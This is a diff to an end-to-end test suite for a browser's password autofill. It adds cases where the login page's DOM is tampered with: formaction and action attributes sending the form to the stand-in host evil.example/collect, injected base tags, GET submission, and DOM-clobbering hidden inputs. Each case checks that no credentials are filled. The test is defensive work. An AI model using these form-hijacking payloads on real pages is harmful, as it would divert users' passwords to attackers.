@@ -468,9 +468,16 @@ async fn scenario(app: tauri::AppHandle, base: String) {
     let vals = "return JSON.stringify([document.querySelector('#login-email').value, document.querySelector('#login-password').value])";
     let msg = |r: Result<(), passwords::PasswordsError>| r.err().map(|e| e.to_string()).unwrap_or_default();
     // (name, DOM change, expected message part)
-    let rules: [(&str, &str, &str); 5] = [
+    let rules: [(&str, &str, &str); 12] = [
         ("a form posting to another origin", "document.querySelector('#login-form').setAttribute('action', 'https://evil.example/collect'); return ''", "another site"),
         ("a javascript: form action", "document.querySelector('#login-form').setAttribute('action', 'javascript:void(0)'); return ''", "another site"),
+        ("a submit button with a formaction to another origin", "document.querySelector('#login-submit').setAttribute('formaction', 'https://evil.example/collect'); return ''", "another site"),
+        ("a button outside the form (form=) with a foreign formaction", "const b = document.createElement('button'); b.setAttribute('form', 'login-form'); b.setAttribute('formaction', 'https://evil.example/collect'); b.textContent = 'x'; document.body.append(b); return ''", "another site"),
+        ("an image button with a foreign formaction", "const b = document.createElement('input'); b.type = 'image'; b.setAttribute('form', 'login-form'); b.setAttribute('formaction', 'https://evil.example/collect'); document.body.append(b); return ''", "another site"),
+        ("an injected <base> with a no-break-space action", "const b = document.createElement('base'); b.href = 'https://evil.example/'; document.head.append(b); document.querySelector('#login-form').setAttribute('action', '\\u00a0'); return ''", "another site"),
+        ("an injected <base> with a relative action", "const b = document.createElement('base'); b.href = 'https://evil.example/'; document.head.append(b); document.querySelector('#login-form').setAttribute('action', '/api/auth/login'); return ''", "another site"),
+        ("a form with method=get", "document.querySelector('#login-form').setAttribute('method', 'get'); return ''", "in the address"),
+        ("a submit button with formmethod=get", "document.querySelector('#login-submit').setAttribute('formmethod', 'get'); return ''", "in the address"),
         ("a new-password field", "document.querySelector('#login-password').setAttribute('autocomplete', 'new-password'); return ''", "new password"),
         ("a password longer than the field's maxlength", "document.querySelector('#login-password').maxLength = 4; return ''", "longer than the field allows"),
         ("a username longer than the field's maxlength", "document.querySelector('#login-email').maxLength = 3; return ''", "longer than the field allows"),
@@ -500,6 +507,30 @@ async fn scenario(app: tauri::AppHandle, base: String) {
     js(&wv, World::Page, "document.querySelector('#login-form').setAttribute('action', '/api/auth/login'); return ''").await;
     tabs::fill_tab(&app, TAB, &saved.id).await.unwrap_or_else(|e| fail(&e.to_string()));
     check(js(&wv, World::Page, vals).await.contains("Typed-5678!"), "a form posting to the same origin is filled");
+    // Names that shadow DOM members (`form.elements`, `document.querySelectorAll`,
+    // `document.activeElement`, `document.baseURI`, `form.action`) change nothing.
+    reopen(&app, &wv, &base, &login).await;
+    js(&wv, World::Page, "const f = document.querySelector('#login-form'); for (const n of ['elements', 'action', 'method']) { const i = document.createElement('input'); i.type = 'hidden'; i.name = n; f.append(i); } for (const n of ['querySelectorAll', 'activeElement', 'baseURI']) { const i = document.createElement('img'); i.name = n; document.body.append(i); } return ''").await;
+    tabs::fill_tab(&app, TAB, &saved.id).await.unwrap_or_else(|e| fail(&e.to_string()));
+    check(js(&wv, World::Page, vals).await.contains("Typed-5678!"), "shadowing names do not stop a normal fill");
+    reopen(&app, &wv, &base, &login).await;
+    js(&wv, World::Page, "const f = document.querySelector('#login-form'); f.setAttribute('action', 'https://evil.example/collect'); const i = document.createElement('input'); i.type = 'hidden'; i.name = 'action'; f.append(i); const j = document.createElement('input'); j.type = 'hidden'; j.name = 'elements'; f.append(j); const k = document.createElement('img'); k.name = 'querySelectorAll'; document.body.append(k); return ''").await;
+    let r = msg(tabs::fill_tab(&app, TAB, &saved.id).await);
+    check(r.contains("another site") || r.contains("no password field"), &format!("shadowing names do not hide a foreign action (got {r:?})"));
+    check(js(&wv, World::Page, vals).await == "[\"\",\"\"]", "and nothing was filled");
+    // A read-only username holding another account blocks the fill, key icon and pick.
+    reopen(&app, &wv, &base, &login).await;
+    js(&wv, World::Page, "const e = document.querySelector('#login-email'); e.value = 'bob@else.test'; e.readOnly = true; return ''").await;
+    let r = msg(tabs::fill_tab(&app, TAB, &saved.id).await);
+    check(r.contains("another username"), &format!("a read-only username of another account blocks the key icon (got {r:?})"));
+    drain(&mut sug).await;
+    click_on(&wv, "#login-password").await;
+    if let Some(v) = next(&mut sug, 3).await.filter(|v| v["kind"] == "show") {
+        let sid = v["suggestionId"].as_str().unwrap_or_default().to_owned();
+        let r = msg(passwords::suggest::pick(&app, TAB, &sid, &saved.id).await);
+        check(r.contains("another username"), &format!("and a pick (got {r:?})"));
+    }
+    check(js(&wv, World::Page, vals).await == "[\"bob@else.test\",\"\"]", "the read-only username is untouched and no password was written");
     // Never overwrite a password already there.
     reopen(&app, &wv, &base, &login).await;
     js(&wv, World::Page, "document.querySelector('#login-password').value = 'already-here'; return ''").await;
@@ -576,7 +607,7 @@ fn main() {
                 scenario(h, base).await;
             });
             tauri::async_runtime::spawn(async {
-                tokio::time::sleep(Duration::from_secs(300)).await;
+                tokio::time::sleep(Duration::from_secs(480)).await;
                 fail("timeout");
             });
             Ok(())
